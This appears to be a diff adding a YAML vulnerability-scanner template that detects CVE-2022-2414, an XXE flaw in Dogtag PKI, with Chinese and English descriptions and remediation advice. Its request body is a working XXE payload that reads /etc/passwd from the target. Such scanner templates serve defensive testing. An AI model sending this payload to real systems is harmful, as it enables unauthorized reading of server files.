@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2534
+CVEId: CVE-2022-2414
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ca/rest/certrequests
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <!--?xml version="1.0" ?-->
+      <!DOCTYPE replace [<!ENTITY ent SYSTEM "file:///etc/passwd"> ]>
+      <CertEnrollmentRequest>
+      <Attributes/>
+      <ProfileID>&ent;</ProfileID>
+
+      </CertEnrollmentRequest>
+    AdditionalParams: ""
+    Remark: 探测请求：XXE 实体读取 /etc/passwd
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 'root:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Dogtag PKI XML实体注入漏洞 CVE-2022-2414
+    Description: |-
+      Dogtag PKI 的XML解析器存在安全漏洞，该漏洞源于在分析 XML 文档时访问外部实体可能会导致 XML 外部实体 （XXE） 攻击。此漏洞允许远程攻击者通过发送特制的 HTTP 请求来潜在地检索任意文件的内容。
+      XXE 实体指向 file:///etc/passwd，响应命中 root: 即判定；只读探测。
+      XXE 不回显（需 OOB）或禁用外部实体时漏报。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: plain title="Identity Management"
+  en:
+    Name: Dogtag XXE
+    Description: |-
+      XXE entity points at file:///etc/passwd; "root:" in the response confirms it. Read-only.
+      Misses for non-echoing XXE or disabled external entities.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: Dogtag
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2022-2414
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
